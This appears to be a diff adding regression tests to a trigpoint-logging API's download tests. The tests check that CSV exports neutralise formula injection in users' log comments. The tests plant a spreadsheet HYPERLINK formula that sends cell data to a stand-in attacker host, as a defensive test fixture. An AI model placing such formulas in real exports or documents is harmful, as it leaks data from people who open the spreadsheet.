@@ -5,6 +5,8 @@ Tests trigpoint export in various formats (CSV, GeoJSON, KML, GPX, KMZ)
 and personal data download functionality.
 """
 
+import csv
+import io
 import uuid
 from datetime import date, time
 
@@ -452,6 +454,66 @@ class TestDownloadTrigsFilters:
 
         assert response.status_code == 200
         # The CSV should include log-related columns when include_my_logs=true
+
+
+class TestCsvFormulaNeutralised:
+    """Member-written text can't become a formula in a CSV export (run-3 #61)."""
+
+    FORMULA = '=HYPERLINK("https://evil.example/?"&A2,"click")'
+
+    def _plant_formula(self, db, download_test_data) -> None:
+        log = download_test_data["logs"][0]
+        log.comment = self.FORMULA
+        db.add(log)
+        db.commit()
+
+    def test_other_members_log_comment_is_neutralised(
+        self, client: TestClient, download_test_data, mock_rate_limiter, db
+    ):
+        """The reported path: a member exports another member's logs."""
+        author = download_test_data["user"]
+        suffix = download_test_data["suffix"]
+        self._plant_formula(db, download_test_data)
+
+        reader = User(
+            name=f"CsvReader_{suffix}",
+            email=f"csvreader_{suffix}@example.invalid",
+            email_valid="Y",
+            public_ind="Y",
+        )
+        db.add(reader)
+        db.commit()
+
+        response = client.get(
+            f"/v1/downloads/trigs?format=csv&name={suffix}"
+            f"&include_my_logs=true&logged_by={author.id}",
+            headers={"Authorization": f"Bearer auth0_user_{reader.id}"},
+        )
+
+        assert response.status_code == 200
+        rows = list(csv.DictReader(io.StringIO(response.text)))
+        comments = [r["log_comment"] for r in rows if r["log_comment"]]
+        assert "'" + self.FORMULA in comments
+        assert self.FORMULA not in comments
+        # Negative longitudes are still written as numbers
+        assert any(r["wgs_long"].startswith("-") for r in rows)
+
+    def test_my_data_csv_comment_is_neutralised(
+        self, client: TestClient, download_test_data, mock_rate_limiter, db
+    ):
+        user = download_test_data["user"]
+        self._plant_formula(db, download_test_data)
+
+        response = client.get(
+            "/v1/downloads/my-data?format=csv",
+            headers={"Authorization": f"Bearer auth0_user_{user.id}"},
+        )
+
+        assert response.status_code == 200
+        rows = list(csv.DictReader(io.StringIO(response.text)))
+        comments = [r["comment"] for r in rows]
+        assert "'" + self.FORMULA in comments
+        assert self.FORMULA not in comments
 
 
 class TestDownloadTrigsCount:
